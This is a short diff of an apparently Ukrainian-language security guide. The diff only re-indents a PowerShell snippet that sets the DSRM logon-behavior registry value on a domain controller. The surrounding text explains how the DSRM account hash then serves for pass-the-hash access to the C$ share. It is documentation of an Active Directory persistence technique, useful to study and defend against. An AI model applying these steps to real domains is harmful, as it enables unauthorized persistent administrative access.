@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Отриманий хеш можна використати в сесії pass-the-hash для доступу до таких ресурсів, як адміністративна шара `C$`. Для цього локального облікового запису використовуйте ім’я комп’ютера контролера домену як значення `/domain`:<sup>[[3]](#references)</sup>
